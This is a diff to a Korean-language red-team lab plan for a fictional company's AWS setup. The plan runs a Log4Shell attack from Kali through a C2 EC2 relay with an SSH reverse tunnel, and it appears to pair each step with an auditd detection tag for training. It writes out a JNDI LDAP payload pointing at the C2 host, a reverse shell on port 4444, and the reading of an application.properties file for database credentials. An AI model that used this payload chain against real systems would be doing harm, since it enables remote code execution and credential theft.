@@ -20,7 +20,7 @@
 | 웹 SG Egress 1~4단계 전체 허용 | 기준선 | 동일 §3 |
 | ALB SG에 Kali 공인 IP `/32` 등록 | 실습일 갱신 | `safety-checklist.md` §2 |
 | `OPT_WG` G1 허용(웹→DB 3306) | 기준선 | `onprem-pfsense-suricata.md` §3 |
-| `[미정 O-06]` Kali가 콜백(LDAP·HTTP·리버스셸)을 받을 수 있는 공인 경로 | **확정 필요** | 웹 EC2의 외부 출구는 게이트웨이 EIP. Kali는 교육장 NAT 뒤에 있어 인바운드 수신 경로가 필요 |
+| C2 EC2 `skylogis-c2-ec2`(`10.30.10.20`, EIP) + Kali SSH 리버스 터널 | 확정 (D-32) | 웹 EC2 → C2 EC2 VPC 로컬 경로. Kali가 `ssh -R` 터널로 1389·8888·4444 중계 |
 
 ## 3. 수행 절차
 
@@ -30,16 +30,16 @@ sequenceDiagram
   participant K as Kali
   participant ALB as ALB
   participant W as 웹 EC2 Spring
-  participant L as 콜백 수신점 미정 O-06
+  participant C2 as skylogis-c2-ec2 10.30.10.20
   participant FW as SKY-FW01
   participant DB as SKY-DB01
   K->>ALB: GET /api/shipments + JNDI 페이로드 헤더
   ALB->>W: 전달 · Nginx 경유
   W->>W: Log4j가 헤더 로깅 → JNDI lookup
-  W->>L: LDAP 질의 · 게이트웨이 EIP로 SNAT
-  L-->>W: 원격 클래스 참조
-  W->>L: 리버스셸 연결
-  L->>W: application.properties 열람
+  W->>C2: LDAP 질의 10.30.10.20:1389 (VPC 로컬)
+  C2-->>W: 원격 클래스 참조 (SSH 터널 → Kali)
+  W->>C2: 리버스셸 10.30.10.20:4444 (VPC 로컬)
+  K->>W: application.properties 열람 (C2 터널 경유)
   W->>FW: webapp_user 접속 · WireGuard
   FW->>DB: 3306 · G1 허용
   DB-->>W: employees 20명
@@ -51,7 +51,7 @@ sequenceDiagram
 | --- | --- | --- | --- |
 | A1-01 | 정상 배송 조회로 포털 응답·헤더 확인 | Kali → ALB 443 | 정찰 기준 요청 |
 | A1-02 | JNDI 페이로드를 `X-Api-Version` 헤더(우선) 또는 `User-Agent`, URL 인코딩 `trackingNo`로 전송 | Kali → ALB → Nginx → Spring | 쿼리 파라미터는 반드시 URL 인코딩(Tomcat 400 회피) |
-| A1-03 | 웹 EC2가 공격자 LDAP 참조 서버에 질의 → 원격 클래스 로드 → 리버스셸 | 웹 EC2 → GW SNAT(EIP) → Kali 콜백 수신점 | 공개 Log4Shell 실습 도구(LDAP 참조 서버) 사용. 페이로드는 셸 연결만 수행 |
+| A1-03 | 웹 EC2가 C2 EC2의 LDAP 참조 서버에 질의 → 원격 클래스 로드 → 리버스셸 | 웹 EC2(`10.30.20.10`) → C2 EC2(`10.30.10.20`:1389·8888·4444) VPC 로컬 경로. C2 EC2 ← SSH 리버스 터널 ← Kali | JNDI 페이로드: `${jndi:ldap://10.30.10.20:1389/...}`. 셸 연결만 수행 |
 | A1-04 | 셸 정찰: `id`, `hostname`, `ip a`, 프로세스·네트워크 확인 | 웹 EC2 내부 | auditd `web_app_exec` 발생 |
 | A1-05 | `cat /etc/skylogis/application.properties` → `webapp_user` 획득 | 웹 EC2 내부 | auditd `skylogis_cred_access` |
 | A1-06 | DB 접속 (EC2의 MySQL 클라이언트 또는 업로드한 정적 클라이언트, 혹은 Kali에서 터널) → `SHOW TABLES;` | 웹 EC2 → WireGuard → `SKY-FW01` → `SKY-DB01:3306` | 출발지 `10.30.20.10`으로 기록됨 |
